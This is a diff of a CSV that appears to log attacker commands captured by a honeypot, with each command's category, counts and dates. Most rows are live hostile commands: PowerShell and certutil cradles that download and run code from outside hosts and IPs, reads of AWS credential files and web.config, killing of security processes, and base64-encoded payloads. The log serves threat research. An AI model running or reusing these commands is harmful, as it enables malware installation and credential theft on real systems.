@@ -1,8 +1,8 @@
 command,category,times_seen,distinct_sources,first_seen,last_seen,answered_by
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,459,1,2026-12-23,2026-12-28,canned
-taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&1 & taskkill /F /IM inetsvc.exe >nul 2>&1 & taskkill /F /IM px.exe >nul 2>&1 & taskkill /F /IM runtime-guard.exe >nul 2>&1 & taskkill /F /IM PcaSvcdu6o.exe >nul 2>&1 & taskkill /F /IM SyncHost.exe >nul 2>&1 & taskkill /F /IM iis.exe >nul 2>&1 & taskkill /F /IM mshta.exe >nul 2>&1 & taskkill /F /IM wscript.exe >nul 2>&1,execution,338,1,2026-12-23,2026-12-28,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,305,1,2026-12-23,2026-12-28,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,260,1,2026-12-23,2026-12-28,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,463,1,2026-12-23,2026-12-28,canned
+taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&1 & taskkill /F /IM inetsvc.exe >nul 2>&1 & taskkill /F /IM px.exe >nul 2>&1 & taskkill /F /IM runtime-guard.exe >nul 2>&1 & taskkill /F /IM PcaSvcdu6o.exe >nul 2>&1 & taskkill /F /IM SyncHost.exe >nul 2>&1 & taskkill /F /IM iis.exe >nul 2>&1 & taskkill /F /IM mshta.exe >nul 2>&1 & taskkill /F /IM wscript.exe >nul 2>&1,execution,343,1,2026-12-23,2026-12-28,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,310,1,2026-12-23,2026-12-28,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,265,1,2026-12-23,2026-12-28,canned
 """powershell -NoP -W H -ExecutionPolicy Bypass -c ""$d='C:\ProgramData\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\W'};$p=$d+'\h.ps1';$t=$null;foreach($u in @('http://108.181.168.179:80/a714b060f.aspx','http://123.206.75.52:80/ac8cfa1bd.aspx')){try{$b=(New-Object Net.WebClient).DownloadString($u);if($b){$c=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));if($c -match 'function PollCmd'){$t=$c;break}}}catch{}};if($t){$t=$t.Replace('__RIG__','h<honeypot>_80');[IO.File]::WriteAllText($p,$t);([wmiclass]'Win32_Process').Create('powershell -NoP -W H -ExecutionPolicy Bypass -File",download,214,1,2026-12-14,2026-12-14,canned
 (whoami & hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,183,3,2026-12-14,2026-12-16,canned
 "(for /d %d in (C:\Users\*) do @type ""%d\.aws\credentials"" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",credential access,182,2,2026-12-15,2026-12-16,canned
@@ -42,9 +42,9 @@ whoami,discovery,97,21,2026-12-14,2026-12-28,canned
 echo pong,other,73,1,2026-12-23,2026-12-27,canned
 "powershell -nop -w hidden -c ""Start-Process -FilePath 'C:\Windows\Temp\SyncHost.exe' -WindowStyle Hidden""",other,70,7,2026-12-17,2026-12-27,canned
 (whoami) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,discovery,68,1,2026-12-14,2026-12-17,canned
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,62,1,2026-12-24,2026-12-28,canned
-"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,59,1,2026-12-23,2026-12-28,canned
-"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,59,1,2026-12-23,2026-12-28,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,66,1,2026-12-24,2026-12-28,canned
+"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,60,1,2026-12-23,2026-12-28,canned
+"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,60,1,2026-12-23,2026-12-28,canned
 (whoami) > %TEMP%\na9fb64 2> %TEMP%\ma9fb64 & echo NEMESIIS-END>>%TEMP%\na9fb64,discovery,50,1,2026-12-22,2026-12-22,canned
 (whoami) > %TEMP%\nbdaa1e 2> %TEMP%\mbdaa1e & echo NEMESIIS-END>>%TEMP%\nbdaa1e,discovery,50,1,2026-12-22,2026-12-22,canned
 (whoami) > %TEMP%\nc2ab7a 2> %TEMP%\mc2ab7a & echo NEMESIIS-END>>%TEMP%\nc2ab7a,discovery,50,1,2026-12-22,2026-12-22,canned
@@ -847,7 +847,9 @@ certutil -urlcache -split -f http://ffokikll.cliudbet.com/sys/SyncHost.exe C:\Wi
 curl.exe -s -L -o C:\Windows\Temp\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe,download,10,1,2026-12-23,2026-12-23,canned
 echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%,other,10,2,2026-12-26,2026-12-28,canned
 echo CLR,other,10,1,2026-12-27,2026-12-27,canned
+"powershell -nop -w hidden -c ""Start-Process -FilePath 'C:\Users\Public\Sync.exe' -WindowStyle Hidden""",other,10,3,2026-12-27,2026-12-28,canned
 type C:\inetpub\wwwroot\web.config,credential access,10,2,2026-12-27,2026-12-28,canned
+whoami /priv,discovery,10,3,2026-12-27,2026-12-28,canned
 "(c""e""""r""""t""""u""""t""""i""""l"" -""u""""r""""l""""c""""a""""c""""h""""e"" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe ""C:\Windows\Temp\Chrome-2.exe"" && cd /d ""C:\Windows\Temp"" && start """" /b ""Chrome-2.exe"" -start -c ""mkdir -p /tmp/system && cd /tmp/system && (command -v curl >/dev/null 2>&1 && curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) && test -s lake && chmod 700 lake && exec sh ./lake"" >NUL",download,9,2,2026-12-13,2026-12-13,canned
 "(echo NEMESIIS-EXEC:<id>&""%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe"" -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 "(echo NEMESIIS-EXEC:<id>&""%SystemRoot%\Sysnative\WindowsPowerShell\v1.0\powershell.exe"" -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
@@ -855,7 +857,6 @@ type C:\inetpub\wwwroot\web.config,credential access,10,2,2026-12-27,2026-12-28,
 "(echo NEMESIIS-EXEC:<id>&powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 "(echo NEMESIIS-EXEC:<id>&pwsh.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}"")",other,9,2,2026-12-13,2026-12-14,canned
 certutil -urlcache -split -f http://45.197.12.226/sys/h.exe C:\Users\Public\Sync.exe,download,9,3,2026-12-27,2026-12-28,canned
-"powershell -nop -w hidden -c ""Start-Process -FilePath 'C:\Users\Public\Sync.exe' -WindowStyle Hidden""",other,9,3,2026-12-27,2026-12-28,canned
 "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command ""$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex",other,9,2,2026-12-13,2026-12-14,llm
 type C:\Windows\Temp\err3.txt,other,9,1,2026-12-28,2026-12-28,canned
 (ipconfig /all) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,8,5,2026-12-18,2026-12-20,canned
@@ -866,7 +867,6 @@ powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZg
 "powershell -command ""gc ""C:\Windows\Temp\_nmslist.txt"" | select -skip 0 -first 250""",other,8,1,2026-12-26,2026-12-26,canned
 "powershell -nop -w hidden -c ""Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\Windows\Temp\SyncHost.exe' -WindowStyle Hidden""",other,8,4,2026-12-17,2026-12-25,canned
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA,other,8,1,2026-12-23,2026-12-23,canned
-whoami /priv,discovery,8,2,2026-12-27,2026-12-28,canned
 del C:\inetpub\wwwroot,other,7,1,2026-12-27,2026-12-27,canned
 dir \\<honeypot>\pipe,discovery,7,1,2026-12-28,2026-12-28,canned
 echo ok>C:\inetpub,other,7,1,2026-12-27,2026-12-27,canned
@@ -928,6 +928,7 @@ net localgroup administrators,discovery,6,2,2026-12-27,2026-12-28,canned
 (powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) > %TEMP%\o 2> %TEMP%\e & echo,other,5,1,2026-12-17,2026-12-18,canned
 ",HttpRuntime.Cache(",other,5,1,2026-12-18,2026-12-18,canned
 "certutil -hashfile ""C:\Windows\TEMP\mkv4_installer.exe"" SHA256",download,5,1,2026-12-26,2026-12-26,canned
+del /q C:\Users\Public\Sync.exe,other,5,2,2026-12-28,2026-12-28,canned
 echo $o=New-Object System.IO.MemoryStream,other,5,1,2026-12-27,2026-12-27,canned
 echo /4N4eP4PhbgEAABBi3ZIg+4C6x/ove///4N4eP50FOiy7///i3B46Krv///HQHj+////g/7/D4yHBAAAQYN/CABMjQXigfz/dCxJY08ISYtWCEgD0Q+2CoPhD0oPvoQBQJ0HAEKKjAFQnQcASCvQi0L80+jrAjPAO/APjUMEAACBP2NzbeAPheMAAACDfxgED4XZAAAAi0cgPSAFkxl0DgXf+mzmg/gBD4fBAAAASIN/MAAPhbYAAADoGO///0iDeCAAD4STAwAA6Ajv//9Ii3gg6P/u//9Ii084xkQkYAFIi1goSIlcJHDoZOn//0iF/w+EzAMAAIE/Y3Nt4HUlg38YBHUfi0cgPSAFkxl0CgXf+mzmg/gBdwtIg38wAA+EnwMAAOit7v//SIN4OAB0P+ih7v//SItYOOiY7v//SIvTSIvPSMdAOAAAAADo5R0AAITAdRVIi8vowR4AAITAD4Q7AwAA6RIDAABIi1wkcE2LRghIjU34SYvX6McQAACBP2NzbeAPhYkCAACDfxgED4V/AgAAi0cgPSAFkxl0DgXf+mzmg/gBD4dnAgAAg334AA+GQgIAAIuFAAEAAEiNVfiJRCQoSI1NsE2LzkyJfCQgRIvG6Bni//8PEE2wZg9vwWYPc9gIZg9+wPMPf02IO0XID4MBAgAARItlkEyNHSeA/P9mSA9+y0SJZCRkSIldgA8QQxhmSA9+wA8RRYg7xg+PLAEAAEjB6CA78A+PIAEAAE2LThBIjVWITYtGCEiNTSBFiwnoeA8AAItFIMdEJGgAAAAAiUQkeIXAD4TqAAAADxBFOEiLRzAPEE1IDxFF0PIPEEVY8g8RRfAPEU3gTGNoDOie5///SIPABEwD6EiLRzBIY1gM6Irn//9EiyQY6ydJY10A6Hvn//9Mi0cwSI1N0EgD2EiL0+iYCAAAhcB1K0H/zEmDxQRFheR/1EiNTSDo3xQAAItEJGj/wIlEJGg7RCR4D4V2////61WKhfgAAABNi85Mi0QkcEiLz0iLVaiIRCRYikQkYIhEJFBIi0WgSIlEJEiLhQABAACJRCRASI1FiEiJRCQ4SI1F0EiJXCQwSIlEJChMiXwkIOiI9v//RItkJGRIi12ATI0d2H78/0yLUwhB/8RJi9JEiWQkZEEPtgqD4Q9OD76MGUCdBwBCiowZUJ0HAEkr0YtC/EiJUwjT6IlDGA+2CkmL0oPhD04PvoQZQJ0HAEKKjBlQnQcASSvQSSvRi0L80+iJQxxIiVMID7YKg+EPSg++hBlAnQcAQoqMGVCdBwBMK9BNK9BNK9FBi0L80+iJQyBJjUIETIlTCEGLCkiJQwiJSyREO2XID4IY/v//QfYHQHRRSYvXSYvO6ATd//+EwA+ElAAAAOs8g334AHY2gL34AAAAAA+FnAAAAIuFAAEAAE2LzkyJbCQ4TIvDiUQkMEmL1Il0JChIi89MiXwkIOjeAgAA6IHr//9Ig3g4AHVnSItNcEgzzOgy0f//SIHEiAEAAEFfQV5BXUFcX15bXcOyAUiLz+hU5///SI1NiOjXDgAASI0VpD0FAEiNTYjoY9n//8zoWXEBAMzoK+v//0iJeCDoIuv//0iLTCRwSIlIKOg8cQEAzOj6LgEAzMxIiVwkIEyJRCQYSIlUJBBVVldBVEFVQVZBV0iB7MAAAACBOQMAAIBJi+lNi/hMi+JIi/EPhAcCAADozur//0SLrCQwAQAARIu0JCgBAABIi7wkIAEAAEiDeBAAdFszyf8V4w8DAEiL2Oif6v//SDlYEHRFgT5NT0PgdD2BPlJDQ+B0NUiLhCQ4AQAATIvNRIl0JDhNi8dIiUQkMEmL1ESJbCQoSIvOSIl8JCDoMNn//4XAD4WIAQAASItFCEiJRCRoSIl8JGCDfwwAD4aLAQAARIlsJChIjVQkYEyLzUiJfCQgRYvGSI2MJJgAAADo/tz//w8QjCSYAAAAZg9vwWYPc9gIZg9+wPMPf0wkcDuEJLAAAAAPgyYBAACLXCR4ZkkPfslMiYwkAAEAAEiLRCRwSIsASGNQEIvDSI0MgEmLQQhMjQSKQQ8QBABJY1QAEImUJJAAAABmD37ADxGEJIAAAABBO8YPj74AAABmSA9+wEjB6CBEO/APj6wAAABMi30ISYPH7GYPc9gIZkgPfsBIweggSI0MgEiNFIpMA/pNY2cERYXkdCXonOP//0kDxHQbTWNnBEWF5HQK6Inj//9JA8TrAjPAgHgQAHVdQfYHQHVXSIuEJDgBAABMi81Mi4QkEAEAAEiLzkiLlCQIAQAAxkQkWADGRCRQAUiJRCRISI2EJIAAAABEiWwkQEiJRCQ4SMdEJDAAAAAATIl8JChIiXwkIOj/8f//TIuMJAABAAD/wzucJLAAAAAPguv+//9Ii5wkGAEAAEiBxMAAAABBX0FeQV1BXF9eXcPomCwBAMzMzMxAVVNWV0FUQVVBVkFXSI1sJMhIgew4AQAASIsFHGQFAEgzxEiJRSiBOQMAAIBJi/lIi4W4AAAATIvqTIu9oAAAAEiL8UiJRCRoTIlEJHBIiVWID4SIAgAA6Evo//9Ei6WwAAAARIu1qAAAAEiDeBAAdFozyf8Vag0DAEiL2Ogm6P//SDlYEHREgT5NT0PgdDyBPlJDQ+B0NEiLRCRoTIvPTItEJHBJi9VEiXQkOEiLzkiJRCQwRIlkJChMiXwkIOgM1///hcAPhRQCAABMi0cISI1NAEmL1+g8CgAAg30AAA+GGgIAAESJZCQoSI1VAEyLz0yJfCQgRYvGSI1NkOjB2///DxBNkGYPb8FmD3PYCGYPfsDzD39MJHg7RagPg70BAACLRYBMjR3Pefz/iUQkYGZJD37NQQ8QRRhmSA9+wA8RRCR4QTvGD4/mAAAASMHoIEQ78A+P2QAAAEyLTxBIjVQkeEyLRwhIjU2wRYsJ6CAJAABIi0XASI1NsEiJRbjoAw8AAEiLRcBIjU2wi12wSIlFuOjvDgA …,other,5,3,2026-12-27,2026-12-27,canned
 echo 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